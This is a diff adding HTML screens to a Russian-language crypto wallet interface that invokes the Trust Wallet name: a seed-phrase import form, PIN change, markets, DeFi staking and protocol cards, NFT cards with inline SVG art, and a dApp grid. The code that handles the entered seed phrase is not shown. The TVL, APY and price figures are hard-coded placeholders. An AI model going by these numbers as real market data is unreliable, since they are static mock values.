+      <div id="importPhraseHint" style="font-size:12px;color:#8A8A8E;margin-top:6px">Введено слов: <span id="importWordCount">0</span></div>
+    </div>
+    <div style="margin-top:16px;background:#fff;border-radius:18px;padding:16px;box-shadow:0 2px 12px rgba(0,0,0,.06)">
+      <div style="font-size:13px;color:#8A8A8E">Количество слов</div>
+      <div style="display:flex;gap:8px;margin-top:10px">
+        <button id="importBtn12" class="filter-chip active" onclick="setImportLen(12,this)" style="flex:1;padding:10px;border-radius:10px;border:1.5px solid #3375BB;background:#EBF2FB;color:#3375BB;font-size:14px;font-weight:600;cursor:pointer">12 слов</button>
+        <button id="importBtn24" class="filter-chip" onclick="setImportLen(24,this)" style="flex:1;padding:10px;border-radius:10px;border:1.5px solid #E5E5EA;background:#fff;color:#8A8A8E;font-size:14px;font-weight:600;cursor:pointer">24 слова</button>
+      </div>
+    </div>
+    <div style="margin-top:20px;padding:12px 14px;background:#FFF3CD;border-radius:12px;display:flex;align-items:flex-start;gap:10px">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="#F5A623" style="flex-shrink:0;margin-top:1px"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>
+      <div style="font-size:12px;color:#856404">Никогда не вводите секретную фразу на ненадёжных сайтах. Trust Wallet никогда не запросит её напрямую.</div>
+    </div>
+    <button id="importConfirmBtn" class="btn-primary" style="margin-top:24px;opacity:.45;pointer-events:none" onclick="doImport()">Импортировать кошелёк</button>
+  </div>
+</div>
+
+<!-- ── SCREEN: Change PIN ── -->
+<div class="screen" id="sPinChange" style="background:#F5F6FA">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('sAccount')"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="15 18 9 12 15 6"/></svg></button>
+    <span class="nav-title">Изменить PIN-код</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body" style="padding:20px 16px 32px">
+    <div style="background:#fff;border-radius:18px;padding:20px 16px;box-shadow:0 2px 12px rgba(0,0,0,.06);display:flex;flex-direction:column;gap:16px">
+      <div>
+        <div style="font-size:13px;font-weight:500;color:#8A8A8E;margin-bottom:8px">Текущий PIN-код</div>
+        <input id="pinCurrent" type="password" inputmode="numeric" maxlength="6" placeholder="• • • • • •" style="width:100%;box-sizing:border-box;border:1.5px solid #E5E5EA;border-radius:12px;padding:14px;font-size:20px;letter-spacing:8px;text-align:center;outline:none;font-family:inherit" oninput="checkPinForm()">
+      </div>
+      <div>
+        <div style="font-size:13px;font-weight:500;color:#8A8A8E;margin-bottom:8px">Новый PIN-код</div>
+        <input id="pinNew" type="password" inputmode="numeric" maxlength="6" placeholder="• • • • • •" style="width:100%;box-sizing:border-box;border:1.5px solid #E5E5EA;border-radius:12px;padding:14px;font-size:20px;letter-spacing:8px;text-align:center;outline:none;font-family:inherit" oninput="checkPinForm()">
+      </div>
+      <div>
+        <div style="font-size:13px;font-weight:500;color:#8A8A8E;margin-bottom:8px">Повторите новый PIN-код</div>
+        <input id="pinConfirm" type="password" inputmode="numeric" maxlength="6" placeholder="• • • • • •" style="width:100%;box-sizing:border-box;border:1.5px solid #E5E5EA;border-radius:12px;padding:14px;font-size:20px;letter-spacing:8px;text-align:center;outline:none;font-family:inherit" oninput="checkPinForm()">
+      </div>
+      <div id="pinError" style="font-size:13px;color:#FF3B30;display:none"></div>
+    </div>
+    <button id="pinSaveBtn" class="btn-primary" style="margin-top:24px;opacity:.45;pointer-events:none" onclick="doChangePin()">Сохранить PIN-код</button>
+  </div>
+</div>
+
+<!-- ── TX Processing overlay ── -->
+<div class="screen" id="sTx">
+  <div class="spinner"></div>
+  <div class="tx-lbl" id="txLbl">Обработка транзакции…</div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<!-- ── Currency Picker Modal ── -->
+<div id="currencyModal" style="display:none;position:fixed;inset:0;z-index:1000;background:rgba(0,0,0,.45)" onclick="closePicker('currencyModal')">
+  <div onclick="event.stopPropagation()" style="position:absolute;bottom:0;left:0;right:0;background:#fff;border-radius:24px 24px 0 0;padding:0 0 32px;max-height:70vh;overflow-y:auto">
+    <div style="display:flex;align-items:center;justify-content:space-between;padding:16px 20px 12px">
+      <div style="font-size:17px;font-weight:700;color:#1C1C1E">Валюта</div>
+      <button onclick="closePicker('currencyModal')" style="background:none;border:none;font-size:22px;color:#8A8A8E;cursor:pointer;line-height:1">✕</button>
+    </div>
+    <div style="height:1px;background:#F2F2F7;margin:0 16px 8px"></div>
+    <div id="currencyList"></div>
+  </div>
+</div>
+
+<!-- ── Language Picker Modal ── -->
+<div id="langModal" style="display:none;position:fixed;inset:0;z-index:1000;background:rgba(0,0,0,.45)" onclick="closePicker('langModal')">
+  <div onclick="event.stopPropagation()" style="position:absolute;bottom:0;left:0;right:0;background:#fff;border-radius:24px 24px 0 0;padding:0 0 32px;max-height:70vh;overflow-y:auto">
+    <div style="display:flex;align-items:center;justify-content:space-between;padding:16px 20px 12px">
+      <div style="font-size:17px;font-weight:700;color:#1C1C1E">Язык</div>
+      <button onclick="closePicker('langModal')" style="background:none;border:none;font-size:22px;color:#8A8A8E;cursor:pointer;line-height:1">✕</button>
+    </div>
+    <div style="height:1px;background:#F2F2F7;margin:0 16px 8px"></div>
+    <div id="langList"></div>
+  </div>
+</div>
+
+<!-- ── SCREEN: Рынки ── -->
+<div class="screen" id="sMarkets">
+  <div class="tab-header">
+    <div class="tab-title">Рынки</div>
+    <div class="tab-search">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+      <input type="text" placeholder="Поиск монет..." oninput="filterCoins(this.value)" id="coinSearch">
+    </div>
+    <div class="filter-row">
+      <button class="filter-chip active" onclick="setCoinFilter('all',this)">Все</button>
+      <button class="filter-chip" onclick="setCoinFilter('top',this)">Топ</button>
+      <button class="filter-chip" onclick="setCoinFilter('defi',this)">DeFi</button>
+      <button class="filter-chip" onclick="setCoinFilter('layer1',this)">Layer 1</button>
+      <button class="filter-chip" onclick="setCoinFilter('nft',this)">NFT</button>
+    </div>
+  </div>
+
+  <div class="tab-section">
+    <div class="tab-section-title">🔥 Лидеры роста</div>
+    <div class="movers-row" id="moversRow"></div>
+  </div>
+
+  <div class="tab-section" style="margin-top:16px">
+    <div class="tab-section-title">Все активы</div>
+    <div class="coin-card" id="coinList"></div>
+  </div>
+</div>
+
+<!-- ── SCREEN: DeFi ── -->
+<div class="screen" id="sDeFi">
+  <div class="tab-header">
+    <div class="tab-title">DeFi</div>
+    <div class="filter-row" style="padding-bottom:12px">
+      <button class="filter-chip active" onclick="setDefiTab('stake',this)">Стейкинг</button>
+      <button class="filter-chip" onclick="setDefiTab('farm',this)">Фарминг</button>
+      <button class="filter-chip" onclick="setDefiTab('lend',this)">Кредиты</button>
+    </div>
+  </div>
+
+  <div class="defi-hero">
+    <div class="defi-hero-lbl">Общая стоимость заблокированных активов</div>
+    <div class="defi-hero-val">$48.73B</div>
+    <div class="defi-hero-sub">↑ +3.21% за 24 часа</div>
+    <div class="defi-stats">
+      <div class="defi-stat">
+        <div class="defi-stat-val">12.4%</div>
+        <div class="defi-stat-lbl">Ср. APY</div>
+      </div>
+      <div class="defi-stat">
+        <div class="defi-stat-val">$2.1B</div>
+        <div class="defi-stat-lbl">Объём</div>
+      </div>
+      <div class="defi-stat">
+        <div class="defi-stat-val">847</div>
+        <div class="defi-stat-lbl">Протоколы</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Stake SOL card -->
+  <div class="stake-card">
+    <div class="stake-header">
+      <div class="stake-ico">◎</div>
+      <div>
+        <div class="stake-name">Стейкинг Solana</div>
+        <span class="stake-apy-chip">APY 6.8%</span>
+      </div>
+    </div>
+    <div class="stake-row">
+      <span class="stake-lbl">Минимум</span>
+      <span class="stake-val">0.01 SOL</span>
+    </div>
+    <div class="stake-row">
+      <span class="stake-lbl">Период разблокировки</span>
+      <span class="stake-val">2-3 дня</span>
+    </div>
+    <div class="stake-row">
+      <span class="stake-lbl">Валидаторов</span>
+      <span class="stake-val">1,800+</span>
+    </div>
+    <div class="stake-row">
+      <span class="stake-lbl">Ваш баланс</span>
+      <span class="stake-val" id="defiSolBal">0.0000 SOL</span>
+    </div>
+    <button class="stake-btn" onclick="goTo('sStake')">Застейкать SOL</button>
+  </div>
+
+  <div class="tab-section" style="margin-top:0">
+    <div class="tab-section-title">Топ протоколы</div>
+    <div class="protocol-card" onclick="showToast('Открытие Raydium...')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#E84142,#F67C00)">R</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Raydium</div>
+          <div class="protocol-type">DEX · Solana</div>
+          <div class="protocol-tvl">TVL: $1.24B</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">24.3%</div>
+          <div class="protocol-apy-lbl">Макс APY</div>
+        </div>
+      </div>
+    </div>
+    <div class="protocol-card" onclick="showToast('Открытие Marinade...')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#1AA3E8,#0073B7)">M</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Marinade</div>
+          <div class="protocol-type">Liquid Staking · Solana</div>
+          <div class="protocol-tvl">TVL: $890M</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">7.1%</div>
+          <div class="protocol-apy-lbl">APY</div>
+        </div>
+      </div>
+    </div>
+    <div class="protocol-card" onclick="showToast('Открытие Orca...')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#9945FF,#14F195)">O</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Orca</div>
+          <div class="protocol-type">AMM · Solana</div>
+          <div class="protocol-tvl">TVL: $445M</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">18.7%</div>
+          <div class="protocol-apy-lbl">Макс APY</div>
+        </div>
+      </div>
+    </div>
+    <div class="protocol-card" onclick="goTo('sStake')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#00C2FF,#0088CC)">J</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Jito</div>
+          <div class="protocol-type">Liquid Staking · Solana</div>
+          <div class="protocol-tvl">TVL: $2.1B</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">8.4%</div>
+          <div class="protocol-apy-lbl">APY</div>
+        </div>
+      </div>
+    </div>
+    <div class="protocol-card" onclick="showToast('Открытие Kamino...')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#FF6B35,#F7C59F)">K</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Kamino</div>
+          <div class="protocol-type">Lending · Solana</div>
+          <div class="protocol-tvl">TVL: $680M</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">11.2%</div>
+          <div class="protocol-apy-lbl">Макс APY</div>
+        </div>
+      </div>
+    </div>
+    <div class="protocol-card" onclick="showToast('Открытие Ethereum Staking...')">
+      <div class="protocol-row">
+        <div class="protocol-ico" style="background:linear-gradient(135deg,#627EEA,#4B6BD6)">E</div>
+        <div class="protocol-info">
+          <div class="protocol-name">Ethereum Staking</div>
+          <div class="protocol-type">Liquid Staking · ETH</div>
+          <div class="protocol-tvl">TVL: $22.4B</div>
+        </div>
+        <div class="protocol-right">
+          <div class="protocol-apy">4.2%</div>
+          <div class="protocol-apy-lbl">APY</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── SCREEN: Обзор ── -->
+<div class="screen" id="sDiscover">
+  <div class="tab-header">
+    <div class="tab-title">Обзор</div>
+    <div class="tab-search">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+      <input type="text" placeholder="Поиск dApps..." id="dappSearch">
+    </div>
+    <div class="filter-row">
+      <button class="filter-chip active" onclick="setDiscoverTab('all',this)">Все</button>
+      <button class="filter-chip" onclick="setDiscoverTab('dex',this)">DEX</button>
+      <button class="filter-chip" onclick="setDiscoverTab('nft',this)">NFT</button>
+      <button class="filter-chip" onclick="setDiscoverTab('games',this)">Игры</button>
+      <button class="filter-chip" onclick="setDiscoverTab('social',this)">Социальные</button>
+    </div>
+  </div>
+
+  <div class="discover-banner" onclick="showToast('Открытие Magic Eden NFT...')">
+    <div class="banner-content">
+      <span class="banner-tag">🔥 Тренд</span>
+      <div class="banner-title">Magic Eden NFT<br>Маркетплейс</div>
+    </div>
+    <div class="banner-dots">
+      <div class="banner-dot active"></div>
+      <div class="banner-dot"></div>
+      <div class="banner-dot"></div>
+    </div>
+  </div>
+
+  <div class="tab-section">
+    <div class="tab-section-title">🏆 Популярные NFT</div>
+  </div>
+  <div class="nft-row">
+
+    <!-- DeGods -->
+    <div class="nft-card" onclick="openNft(0)">
+      <div class="nft-img">
+        <svg viewBox="0 0 158 158" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <radialGradient id="dg-bg" cx="50%" cy="35%"><stop offset="0%" stop-color="#2A1F3D"/><stop offset="100%" stop-color="#08040F"/></radialGradient>
+            <radialGradient id="dg-glow" cx="50%" cy="50%"><stop offset="0%" stop-color="#D4AF37" stop-opacity=".4"/><stop offset="100%" stop-color="#D4AF37" stop-opacity="0"/></radialGradient>
+          </defs>
+          <rect width="158" height="158" fill="url(#dg-bg)"/>
+          <line x1="0" y1="79" x2="158" y2="79" stroke="rgba(212,175,55,.05)" stroke-width="1"/>
+          <line x1="79" y1="0" x2="79" y2="158" stroke="rgba(212,175,55,.05)" stroke-width="1"/>
+          <!-- Crown -->
+          <polygon points="48,48 57,26 66,44 79,22 92,44 101,26 110,48" fill="#D4AF37"/>
+          <rect x="48" y="44" width="62" height="9" rx="3" fill="#D4AF37"/>
+          <circle cx="57" cy="33" r="5" fill="#E8224A"/><circle cx="79" cy="27" r="6" fill="#3355FF"/><circle cx="101" cy="33" r="5" fill="#22DD66"/>
+          <!-- Eye glow bg -->
+          <ellipse cx="64" cy="88" rx="18" ry="18" fill="url(#dg-glow)"/>
+          <ellipse cx="94" cy="88" rx="18" ry="18" fill="url(#dg-glow)"/>
+          <!-- Skull face -->
+          <ellipse cx="79" cy="90" rx="30" ry="33" fill="#E8E0D0"/>
+          <ellipse cx="58" cy="78" rx="6" ry="5" fill="#D0C4B4" opacity=".5"/>
+          <ellipse cx="100" cy="78" rx="6" ry="5" fill="#D0C4B4" opacity=".5"/>
+          <!-- Eye sockets -->
+          <ellipse cx="66" cy="86" rx="12" ry="13" fill="#08040F"/>
+          <ellipse cx="92" cy="86" rx="12" ry="13" fill="#08040F"/>
+          <!-- Golden iris -->
+          <ellipse cx="66" cy="86" rx="7.5" ry="8.5" fill="#D4AF37"/>
+          <ellipse cx="92" cy="86" rx="7.5" ry="8.5" fill="#D4AF37"/>
+          <ellipse cx="66" cy="86" rx="3" ry="3.5" fill="#08040F"/>
+          <ellipse cx="92" cy="86" rx="3" ry="3.5" fill="#08040F"/>
+          <circle cx="68" cy="84" r="1.5" fill="#fff" opacity=".8"/>
+          <circle cx="94" cy="84" r="1.5" fill="#fff" opacity=".8"/>
+          <!-- Nose -->
+          <path d="M74 99 L79 104 L84 99" fill="#C0B8A4" stroke="#A8A098" stroke-width="1"/>
+          <ellipse cx="75" cy="100" rx="2.5" ry="2" fill="#08040F" opacity=".5"/>
+          <ellipse cx="83" cy="100" rx="2.5" ry="2" fill="#08040F" opacity=".5"/>
+          <!-- Teeth -->
+          <rect x="62" y="106" width="34" height="12" rx="2.5" fill="#fff"/>
+          <line x1="69" y1="106" x2="69" y2="118" stroke="#E0D8C8" stroke-width="1.5"/>
+          <line x1="75" y1="106" x2="75" y2="118" stroke="#E0D8C8" stroke-width="1.5"/>
+          <line x1="79" y1="106" x2="79" y2="118" stroke="#E0D8C8" stroke-width="1.5"/>
+          <line x1="83" y1="106" x2="83" y2="118" stroke="#E0D8C8" stroke-width="1.5"/>
+          <line x1="89" y1="106" x2="89" y2="118" stroke="#E0D8C8" stroke-width="1.5"/>
+          <!-- Chain collar -->
+          <rect x="44" y="120" width="70" height="12" rx="6" fill="#D4AF37"/>
+          <circle cx="57" cy="126" r="4" fill="none" stroke="#B8860B" stroke-width="1.8"/>
+          <circle cx="70" cy="129" r="4" fill="none" stroke="#B8860B" stroke-width="1.8"/>
+          <circle cx="79" cy="130" r="5" fill="#D4AF37" stroke="#B8860B" stroke-width="1.8"/>
+          <circle cx="88" cy="129" r="4" fill="none" stroke="#B8860B" stroke-width="1.8"/>
+          <circle cx="101" cy="126" r="4" fill="none" stroke="#B8860B" stroke-width="1.8"/>
+        </svg>
+      </div>
+      <div class="nft-info">
+        <div class="nft-name">DeGods #4721</div>
+        <div class="nft-floor">Floor: 42 SOL</div>
+        <div class="nft-change">↑ +12.4%</div>
+        <button class="nft-buy-quick" onclick="event.stopPropagation();openNft(0)">Купить</button>
+      </div>
+    </div>
+
+    <!-- Okay Bears -->
+    <div class="nft-card" onclick="openNft(1)">
+      <div class="nft-img">
+        <svg viewBox="0 0 158 158" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <linearGradient id="ob-bg" x1="0%" y1="0%" x2="0%" y2="100%"><stop offset="0%" stop-color="#87CEEB"/><stop offset="100%" stop-color="#3A7BD5"/></linearGradient>
+            <linearGradient id="ob-gr" x1="0%" y1="0%" x2="0%" y2="100%"><stop offset="0%" stop-color="#7CB342"/><stop offset="100%" stop-color="#4CAF50"/></linearGradient>
+          </defs>
+          <rect width="158" height="158" fill="url(#ob-bg)"/>
+          <!-- Ground -->
+          <ellipse cx="79" cy="152" rx="79" ry="22" fill="url(#ob-gr)"/>
+          <!-- Sun -->
+          <circle cx="126" cy="28" r="16" fill="#FFD700" opacity=".85"/>
+          <line x1="126" y1="8" x2="126" y2="12" stroke="#FFD700" stroke-width="2.5" stroke-linecap="round" opacity=".6"/>
+          <line x1="142" y1="14" x2="139" y2="17" stroke="#FFD700" stroke-width="2.5" stroke-linecap="round" opacity=".6"/>
+          <line x1="146" y1="28" x2="142" y2="28" stroke="#FFD700" stroke-width="2.5" stroke-linecap="round" opacity=".6"/>
+          <!-- Cloud -->
+          <ellipse cx="32" cy="34" rx="20" ry="11" fill="#fff" opacity=".85"/>
+          <ellipse cx="46" cy="28" rx="14" ry="10" fill="#fff" opacity=".85"/>
+          <!-- Ears -->
+          <circle cx="40" cy="60" r="18" fill="#7A4A28"/>
+          <circle cx="118" cy="60" r="18" fill="#7A4A28"/>
+          <circle cx="40" cy="60" r="10" fill="#C07848"/>
+          <circle cx="118" cy="60" r="10" fill="#C07848"/>
+          <!-- Head -->
+          <circle cx="79" cy="88" r="42" fill="#9A5A38"/>
+          <!-- Muzzle -->
+          <ellipse cx="79" cy="102" rx="26" ry="20" fill="#C87A50"/>
+          <!-- Eyes white -->
+          <circle cx="63" cy="78" r="11" fill="#fff"/>
+          <circle cx="95" cy="78" r="11" fill="#fff"/>
+          <!-- Laser eyes -->
+          <circle cx="63" cy="78" r="7" fill="#111"/>
+          <circle cx="95" cy="78" r="7" fill="#111"/>
+          <ellipse cx="63" cy="78" rx="7" ry="3.5" fill="#FF0000" opacity=".75"/>
+          <ellipse cx="95" cy="78" rx="7" ry="3.5" fill="#FF0000" opacity=".75"/>
+          <rect x="70" y="76.5" width="25" height="3" fill="#FF2200" opacity=".55"/>
+          <!-- Eye shine -->
+          <circle cx="66" cy="74" r="2.5" fill="#fff" opacity=".9"/>
+          <circle cx="98" cy="74" r="2.5" fill="#fff" opacity=".9"/>
+          <!-- Nose -->
+          <ellipse cx="79" cy="96" rx="8" ry="6" fill="#3A1808"/>
+          <ellipse cx="76" cy="94" rx="2.5" ry="2" fill="#5A2818" opacity=".5"/>
+          <ellipse cx="82" cy="94" rx="2.5" ry="2" fill="#5A2818" opacity=".5"/>
+          <!-- Mouth smug grin -->
+          <path d="M68 106 L74 113 L86 106" stroke="#3A1808" stroke-width="3" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+          <!-- Gold necklace -->
+          <path d="M46 120 Q79 135 112 120" stroke="#D4AF37" stroke-width="3.5" fill="none" stroke-linecap="round"/>
+          <circle cx="79" cy="132" r="6.5" fill="#D4AF37"/>
+          <text x="79" y="135.5" text-anchor="middle" fill="#8B6914" font-size="7" font-weight="800">OK</text>
+        </svg>
+      </div>
+      <div class="nft-info">
+        <div class="nft-name">Okay Bears #7392</div>
+        <div class="nft-floor">Floor: 28 SOL</div>
+        <div class="nft-change">↑ +8.1%</div>
+        <button class="nft-buy-quick" onclick="event.stopPropagation();openNft(1)">Купить</button>
+      </div>
+    </div>
+
+    <!-- Claynosaurz -->
+    <div class="nft-card" onclick="openNft(2)">
+      <div class="nft-img">
+        <svg viewBox="0 0 158 158" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <linearGradient id="clay-bg" x1="0%" y1="0%" x2="100%" y2="100%"><stop offset="0%" stop-color="#FF7043"/><stop offset="100%" stop-color="#BF360C"/></linearGradient>
+          </defs>
+          <rect width="158" height="158" fill="url(#clay-bg)"/>
+          <!-- Polka dot pattern bg -->
+          <circle cx="20" cy="20" r="6" fill="rgba(255,255,255,.08)"/>
+          <circle cx="80" cy="10" r="5" fill="rgba(255,255,255,.08)"/>
+          <circle cx="140" cy="25" r="7" fill="rgba(255,255,255,.08)"/>
+          <circle cx="10" cy="80" r="5" fill="rgba(255,255,255,.08)"/>
+          <circle cx="148" cy="90" r="6" fill="rgba(255,255,255,.08)"/>
+          <!-- Ground shadow -->
+          <ellipse cx="79" cy="148" rx="48" ry="12" fill="rgba(0,0,0,.25)"/>
+          <!-- Tail -->
+          <path d="M40 120 Q22 132 26 146 Q30 150 40 140 Q50 130 55 122" fill="#5B9E2A" stroke="#4A8818" stroke-width="2"/>
+          <!-- Body -->
+          <ellipse cx="82" cy="112" rx="33" ry="28" fill="#6DB33F"/>
+          <!-- Belly lighter -->
+          <ellipse cx="82" cy="116" rx="20" ry="18" fill="#8DC860" opacity=".5"/>
+          <!-- Spots -->
+          <ellipse cx="74" cy="107" rx="6" ry="5" fill="#52961E" opacity=".65"/>
+          <ellipse cx="92" cy="120" rx="5" ry="4" fill="#52961E" opacity=".65"/>
+          <!-- Neck -->
+          <rect x="70" y="80" width="26" height="24" rx="10" fill="#6DB33F"/>
+          <!-- Head -->
+          <ellipse cx="96" cy="66" rx="34" ry="27" fill="#6DB33F"/>
+          <!-- Snout -->
+          <ellipse cx="120" cy="74" rx="18" ry="13" fill="#7DC450"/>
+          <!-- Nostrils -->
+          <circle cx="115" cy="68" r="3" fill="#3A700C"/>
+          <circle cx="124" cy="68" r="3" fill="#3A700C"/>
+          <!-- Big teeth chomping -->
+          <rect x="106" y="65" width="9" height="16" rx="3.5" fill="#fff"/>
+          <rect x="117" y="65" width="9" height="16" rx="3.5" fill="#fff"/>
+          <rect x="128" y="68" width="8" height="13" rx="3" fill="#fff"/>
+          <!-- Lower jaw shadow -->
+          <rect x="106" y="78" width="30" height="4" rx="2" fill="#4A8818" opacity=".3"/>
+          <!-- Googly eye (white + colored iris + black pupil + shine) -->
+          <circle cx="82" cy="52" r="17" fill="#fff" stroke="#2A5A08" stroke-width="2"/>
+          <circle cx="84" cy="54" r="11" fill="#FF5722"/>
+          <circle cx="84" cy="54" r="6.5" fill="#1a1a1a"/>
+          <circle cx="87" cy="50" r="3" fill="#fff"/>
+          <circle cx="90" cy="53" r="1.2" fill="#fff" opacity=".7"/>
+          <!-- Eyebrow ridge -->
+          <path d="M66 38 Q82 32 96 40" stroke="#4A8818" stroke-width="4" fill="none" stroke-linecap="round"/>
+          <!-- Back spikes -->
+          <polygon points="68,90 58,66 74,87" fill="#4A8818"/>
+          <polygon points="76,83 68,56 80,80" fill="#4A8818"/>
+          <polygon points="83,78 76,50 87,76" fill="#52961E"/>
+          <!-- Arm -->
+          <ellipse cx="56" cy="112" rx="11" ry="7" fill="#6DB33F" transform="rotate(-25 56 112)"/>
+          <ellipse cx="48" cy="118" rx="7" ry="5" fill="#6DB33F"/>
+          <!-- Claws -->
+          <line x1="44" y1="120" x2="40" y2="125" stroke="#3A700C" stroke-width="2.5" stroke-linecap="round"/>
+          <line x1="48" y1="122" x2="46" y2="128" stroke="#3A700C" stroke-width="2.5" stroke-linecap="round"/>
+          <line x1="52" y1="123" x2="51" y2="129" stroke="#3A700C" stroke-width="2.5" stroke-linecap="round"/>
+        </svg>
+      </div>
+      <div class="nft-info">
+        <div class="nft-name">Claynosaurz #2108</div>
+        <div class="nft-floor">Floor: 15 SOL</div>
+        <div class="nft-change">↑ +5.3%</div>
+        <button class="nft-buy-quick" onclick="event.stopPropagation();openNft(2)">Купить</button>
+      </div>
+    </div>
+
+    <!-- SMB Gen2 -->
+    <div class="nft-card" onclick="openNft(3)">
+      <div class="nft-img">
+        <svg viewBox="0 0 158 158" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <radialGradient id="smb-bg" cx="50%" cy="30%"><stop offset="0%" stop-color="#3D1A6E"/><stop offset="100%" stop-color="#0C041E"/></radialGradient>
+          </defs>
+          <rect width="158" height="158" fill="url(#smb-bg)"/>
+          <!-- Stars -->
+          <circle cx="18" cy="20" r="1.8" fill="#fff" opacity=".9"/>
+          <circle cx="118" cy="14" r="1.2" fill="#fff" opacity=".7"/>
+          <circle cx="142" cy="52" r="1.8" fill="#fff" opacity=".8"/>
+          <circle cx="14" cy="92" r="1.2" fill="#fff" opacity=".6"/>
+          <circle cx="146" cy="108" r="1.8" fill="#fff" opacity=".9"/>
+          <circle cx="28" cy="130" r="1" fill="#fff" opacity=".5"/>
+          <circle cx="132" cy="136" r="1.2" fill="#fff" opacity=".7"/>
+          <circle cx="56" cy="12" r="1.8" fill="#fff" opacity=".8"/>
+          <circle cx="96" cy="8" r="1" fill="#fff" opacity=".6"/>
+          <!-- Purple cap brim -->
+          <ellipse cx="79" cy="52" rx="38" ry="9" fill="#5B21B6"/>
+          <!-- Cap body -->
+          <path d="M41 52 Q44 20 79 18 Q114 20 117 52" fill="#7C3AED"/>
+          <!-- Cap sheen -->
+          <path d="M50 42 Q68 30 90 36" stroke="#A855F7" stroke-width="3" fill="none" opacity=".45" stroke-linecap="round"/>
+          <!-- Cap logo circle -->
+          <circle cx="79" cy="34" r="9" fill="#5B21B6"/>
+          <text x="79" y="37.5" text-anchor="middle" fill="#A855F7" font-size="8" font-weight="800">SMB</text>
+          <!-- Ears -->
+          <circle cx="36" cy="90" r="18" fill="#C07850"/>
+          <circle cx="122" cy="90" r="18" fill="#C07850"/>
+          <circle cx="36" cy="90" r="11" fill="#A05830"/>
+          <circle cx="122" cy="90" r="11" fill="#A05830"/>
+          <!-- Head -->
+          <circle cx="79" cy="97" r="42" fill="#D4856A"/>
+          <!-- Face light muzzle -->
+          <ellipse cx="79" cy="109" rx="26" ry="22" fill="#E8A888"/>
+          <!-- Eyes (large expressive) -->
+          <circle cx="63" cy="87" r="13" fill="#fff"/>
+          <circle cx="95" cy="87" r="13" fill="#fff"/>
+          <!-- Iris -->
+          <circle cx="64" cy="88" r="9" fill="#3D2B1F"/>
+          <circle cx="96" cy="88" r="9" fill="#3D2B1F"/>
+          <!-- Colored iris ring -->
+          <circle cx="64" cy="88" r="6" fill="#7B4A30"/>
+          <circle cx="96" cy="88" r="6" fill="#7B4A30"/>
+          <!-- Pupil -->
+          <circle cx="64" cy="88" r="3" fill="#0A0414"/>
+          <circle cx="96" cy="88" r="3" fill="#0A0414"/>
+          <!-- Eye shines -->
+          <circle cx="68" cy="83" r="3" fill="#fff"/>
+          <circle cx="100" cy="83" r="3" fill="#fff"/>
+          <circle cx="70" cy="85.5" r="1.2" fill="#fff" opacity=".7"/>
+          <circle cx="102" cy="85.5" r="1.2" fill="#fff" opacity=".7"/>
+          <!-- Nose -->
+          <ellipse cx="79" cy="103" rx="7" ry="5" fill="#8A4A38"/>
+          <circle cx="76" cy="101" r="2.2" fill="#6A2818"/>
+          <circle cx="82" cy="101" r="2.2" fill="#6A2818"/>
+          <!-- Happy teeth smile -->
+          <path d="M67 112 Q79 122 91 112" stroke="#8A4A38" stroke-width="3" fill="#fff"/>
+          <line x1="74" y1="112" x2="74" y2="118" stroke="#C08868" stroke-width="1.5"/>
+          <line x1="79" y1="112" x2="79" y2="119" stroke="#C08868" stroke-width="1.5"/>
+          <line x1="84" y1="112" x2="84" y2="118" stroke="#C08868" stroke-width="1.5"/>
+        </svg>
+      </div>
+      <div class="nft-info">
+        <div class="nft-name">SMB Gen2 #5504</div>
+        <div class="nft-floor">Floor: 11 SOL</div>
+        <div class="nft-change">↑ +3.7%</div>
+        <button class="nft-buy-quick" onclick="event.stopPropagation();openNft(3)">Купить</button>
+      </div>
+    </div>
+
+  </div>
+
+  <div class="tab-section">
+    <div class="tab-section-title">⚡ Популярные dApps</div>
+  </div>
+  <div class="dapp-grid">
+    <div class="dapp-card" onclick="showToast('Открытие Jupiter...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#C1D82F,#8AB214);border-radius:14px;color:#fff;font-size:22px">⚡</div>
+      <div class="dapp-name">Jupiter</div>
+      <div class="dapp-cat">DEX агрегатор</div>
+      <div class="dapp-users">2.4M активных</div>
+    </div>
+    <div class="dapp-card" onclick="showToast('Открытие Magic Eden...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#E44D6B,#C13254);border-radius:14px;color:#fff;font-size:22px">✦</div>
+      <div class="dapp-name">Magic Eden</div>
